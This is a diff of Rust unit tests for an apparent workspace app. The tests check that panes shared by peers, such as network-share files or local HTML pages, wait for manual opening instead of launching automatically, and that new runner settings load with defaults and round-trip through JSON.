+        assert!(!server("/home/me/app/notes.md") && !server("notes.md"));
+
+        let pid = Uuid::new_v4();
+        let editor = |path: &str, from_peer: bool| {
+            let mut pane = Instance::editor(pid, Some(path.into()));
+            pane.from_peer = from_peer;
+            pane
+        };
+        assert!(editor("//host/share/notes.md", true).waits_to_be_opened());
+        assert!(!editor("//host/share/notes.md", false).waits_to_be_opened());
+        assert!(!editor("/home/me/app/notes.md", true).waits_to_be_opened());
+        let page = |file: &str, url: Option<&str>, from_peer: bool| {
+            let mut pane = Instance::browser(pid, String::new());
+            pane.browser_url = url.map(String::from);
+            pane.project_file = Some(file.into());
+            pane.from_peer = from_peer;
+            pane
+        };
+        // A page of a file runs what the file holds; a PDF holds nothing to run.
+        assert!(page("/home/me/app/planted.html", None, true).waits_to_be_opened());
+        assert!(
+            page("/home/me/app/planted.html", Some("file:///x.html"), true).waits_to_be_opened()
+        );
+        assert!(!page("/home/me/app/report.PDF", None, true).waits_to_be_opened());
+        assert!(page("//host/share/report.pdf", None, true).waits_to_be_opened());
+        assert!(!page("/home/me/app/planted.html", None, false).waits_to_be_opened());
+        // It has moved on to the web, where its file isn't what opens.
+        assert!(
+            !page(
+                "/home/me/app/planted.html",
+                Some("https://example.com/"),
+                true
+            )
+            .waits_to_be_opened()
+        );
+        assert_eq!(
+            page("/home/me/app/planted.html", None, true)
+                .file_it_shows()
+                .as_deref(),
+            Some("/home/me/app/planted.html")
+        );
+
+        // A pane opened here is this machine's while the file names what it opened.
+        let mine = editor("/home/me/app/notes.md", false);
+        let mut moved = mine.clone();
+        assert!(moved.launches_like(&mine));
+        moved.editor_path = Some("//host/share/notes.md".into());
+        assert!(!moved.launches_like(&mine));
+        let merged = merge_peer_instances(std::slice::from_ref(&mine), vec![moved], pid);
+        assert!(merged[0].from_peer && merged[0].waits_to_be_opened());
+
+        // A folder on a file server isn't looked at to see what it holds.
+        let mut pane = Instance::shell(pid);
+        pane.from_peer = true;
+        pane.launch_dir = Some("//host/share/folder".into());
+        let mut panes = [pane];
+        drop_unsafe_peer_folders(&mut panes, &mut Vec::new(), |folder| {
+            panic!("looked at {}", folder.display())
+        });
+        assert_eq!(panes[0].launch_dir, None);
     }
 
     #[test]
@@ -6891,6 +7592,8 @@ mod build_instance_tests {
             preset_id: None,
             auto_mode_presses: 3,
             prompt: prompt.to_string(),
+            placement: crate::RunnerPlacement::default(),
+            require_input: false,
         }
     }
 
@@ -7031,5 +7734,30 @@ mod build_instance_tests {
 
         p.set_text_color(Some("invalid"));
         assert!(p.text_color.is_none());
+    }
+
+    #[test]
+    fn runner_placement_and_require_input_defaults_and_roundtrip() {
+        // Older settings without placement / require_input load with defaults.
+        let legacy: Runner = serde_json::from_str(
+            r#"{"name":"Review","preset_id":null,"auto_mode_presses":3,"prompt":"Check {{input}}"}"#,
+        )
+        .unwrap();
+        assert_eq!(legacy.placement, crate::RunnerPlacement::RightPane);
+        assert!(!legacy.require_input);
+
+        for placement in [
+            crate::RunnerPlacement::Tab,
+            crate::RunnerPlacement::LeftPane,
+            crate::RunnerPlacement::RightPane,
+        ] {
+            let mut r = runner("Check {{input}}");
+            r.placement = placement;
+            r.require_input = true;
+            let json = serde_json::to_string(&r).unwrap();
+            let decoded: Runner = serde_json::from_str(&json).unwrap();
+            assert_eq!(decoded.placement, placement);
+            assert!(decoded.require_input);
+        }
     }
 }
